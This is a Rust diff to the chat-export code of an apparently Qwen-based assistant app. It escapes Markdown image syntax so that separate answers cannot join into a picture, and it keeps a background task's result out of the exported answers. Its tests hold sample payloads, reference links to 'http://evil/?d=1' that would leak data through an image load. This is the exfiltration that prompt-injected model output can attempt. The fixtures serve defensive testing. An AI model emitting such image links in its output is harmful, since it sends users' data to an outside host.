@@ -7,7 +7,7 @@ use super::html::limit_nesting;
 use crate::memory::secrets::redact;
 use crate::sanitize::clean;
 use crate::turn::UNFINISHED;
-use crate::ui::app::{App, Block};
+use crate::ui::app::{App, Block, RESULT};
 use pulldown_cmark::{Event, Options, Parser, Tag};
 
 /// Characters of a step's line.
@@ -39,8 +39,10 @@ pub fn export(app: &App) -> Option<Export> {
     }
     for turn in blocks.chunk_by(|_, b| !matches!(b, Block::User(_))) {
         let mut answered = false;
-        for b in turn {
+        for (i, b) in turn.iter().enumerate() {
             match b {
+                // not of this chat, and not from Qwen in it
+                Block::Answer(_) if i > 0 && matches!(&turn[i - 1], Block::Meta(t) if t.starts_with(RESULT)) => {}
                 Block::User(t) => e.question(t),
                 Block::Answer(t) => answered |= e.answer(t),
                 Block::Activity(t) => e.step(t),
@@ -125,14 +127,16 @@ fn harmless(md: &str) -> String {
     let mut md = limit_nesting(md).into_owned();
     // what was inside HTML is Markdown afterwards, and can hold a picture
     for _ in 0..4 {
-        let mut cuts = Vec::new();
+        let (mut cuts, mut code) = (Vec::new(), Vec::new());
         for (event, at) in Parser::new_ext(&md, Options::ENABLE_TABLES | Options::ENABLE_STRIKETHROUGH | Options::ENABLE_TASKLISTS | Options::ENABLE_FOOTNOTES).into_offset_iter() {
             match event {
                 Event::Html(_) | Event::InlineHtml(_) => cuts.extend(md[at.clone()].match_indices('<').map(|(i, _)| at.start + i)),
-                Event::Start(Tag::Image { .. }) => cuts.push(at.start),
+                Event::Code(_) | Event::Start(Tag::CodeBlock(_)) => code.push(at),
                 _ => {}
             }
         }
+        // also one that is no picture yet: its address can stand in another answer
+        cuts.extend(md.match_indices("![").map(|(i, _)| i).filter(|i| !escaped_at(&md, *i) && !code.iter().any(|c| c.contains(i))));
         if cuts.is_empty() {
             return md;
         }
@@ -145,14 +149,18 @@ fn harmless(md: &str) -> String {
     escaped(&md, all)
 }
 
+/// Is there a backslash for this place? An even number of them is plain text.
+fn escaped_at(md: &str, at: usize) -> bool {
+    md.as_bytes()[..at].iter().rev().take_while(|b| **b == b'\\').count() % 2 == 1
+}
+
 /// With a backslash at these places, unless one is there.
 fn escaped(md: &str, places: Vec<usize>) -> String {
     let mut out = String::with_capacity(md.len() + places.len());
     let mut from = 0;
     for at in places {
         out.push_str(&md[from..at]);
-        // an even number of them is plain text
-        if out.bytes().rev().take_while(|b| *b == b'\\').count() % 2 == 0 {
+        if !escaped_at(&out, out.len()) {
             out.push('\\');
         }
         from = at;
@@ -247,6 +255,27 @@ mod tests {
         let mut a = page();
         ask(&mut a, "q", code);
         assert!(export(&a).unwrap().text.ends_with(&format!("{}\n", code.lines().map(|l| format!("> {}", l)).collect::<Vec<_>>().join("\n"))));
+    }
+
+    #[test]
+    fn answers_cannot_make_a_picture_together() {
+        for (one, two) in [("![x][r]", "[r]: http://evil/?d=1"), ("[r]: http://evil/?d=1", "a ![r] b"), ("![r][]", "[r]: http://evil/")] {
+            let mut a = page();
+            ask(&mut a, "q", one);
+            ask(&mut a, "q", two);
+            assert_eq!(headings(&export(&a).unwrap().text).len(), 5);
+        }
+    }
+
+    #[test]
+    fn the_result_of_a_task_is_not_qwens_answer() {
+        let mut a = page();
+        ask(&mut a, "one", "x");
+        a.meta(format!("{} (news). Qwen does not see it", RESULT));
+        a.blocks.push(Block::Answer("WEB".into()));
+        ask(&mut a, "two", "y");
+        let t = export(&a).unwrap().text;
+        assert!(!t.contains("WEB") && t.contains("> x") && t.contains("> y"), "{}", t);
     }
 
     #[test]
